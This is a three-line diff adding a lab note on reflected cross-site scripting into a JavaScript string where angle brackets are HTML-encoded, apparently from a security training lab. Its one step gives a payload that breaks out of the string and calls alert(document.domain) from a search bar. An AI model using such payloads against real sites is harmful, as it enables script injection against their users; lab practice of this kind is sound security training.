@@ -1,0 +1,3 @@
+### LAB: Reflected XSS into a JavaScript string with angle brackets HTML encoded
+1. In the search bar enter ":alert(document.domain)//'
+
